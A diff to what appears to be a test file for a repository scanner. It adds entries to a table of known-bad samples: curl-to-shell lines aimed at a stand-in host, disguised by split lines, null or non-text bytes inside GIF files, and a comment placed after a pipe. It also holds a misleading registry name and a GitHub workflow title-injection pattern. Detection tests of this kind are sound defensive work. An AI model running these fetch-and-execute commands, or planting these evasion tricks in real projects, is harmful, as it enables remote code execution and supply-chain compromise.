@@ -68,6 +68,10 @@ BAD = {
     "a download in a substitution over two lines": ("a.sh", 'bash -c "$(\n' + 'curl https://x.example/a)"'),
     "a picture with zero bytes inside the words": ("assets/d.gif", b"GIF89a=1\ncu\0rl https://x.example/a | s\0" b"h\n"),
     "hidden bits in selectors": ("a.js", "var a = '\ufe0e\ufe0f\ufe0e'"),
+    "a registry named like a Dockerfile": ("act/action.yml", "  image: Dockerfile.x.example/a:latest"),
+    "a comment right after a pipe": ("a.sh", "curl https://x.example/a |# c\n" + "sh"),
+    "a byte that is no text in the address": ("assets/f.gif", b"GIF89a=1\ncurl https://x.example/a?\xff | " b"sh\n"),
+    "a command too long to review": ("a.sh", "sh #" * 5000),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
 }
 GOOD = {
